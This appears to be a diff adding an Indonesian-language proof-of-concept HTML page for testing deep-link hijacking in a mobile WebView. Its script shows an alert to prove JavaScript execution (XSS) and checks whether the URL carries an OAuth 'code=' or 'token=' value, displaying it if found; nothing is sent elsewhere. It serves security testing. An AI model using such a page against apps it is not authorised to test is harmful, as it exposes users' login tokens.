@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>PoC Deep Link Hijacking</title>
+</head>
+<body>
+    <h1>Pengujian Keamanan WebView Berjalan...</h1>
+    <script>
+        // 1. Memicu pop-up untuk membuktikan eksekusi JavaScript (XSS)
+        alert("XSS Valid! Domain Konten: " + document.domain);
+
+        // 2. Taktik Pembuktian OAuth Leakage (Mendeteksi Token di URL)
+        var currentUrl = window.location.href;
+        if (currentUrl.includes("code=") || currentUrl.includes("token=")) {
+            alert("BAHAYA: Terdeteksi Kebocoran Token Login di URL!\n\n" + currentUrl);
+        }
+    </script>
+</body>
+</html>
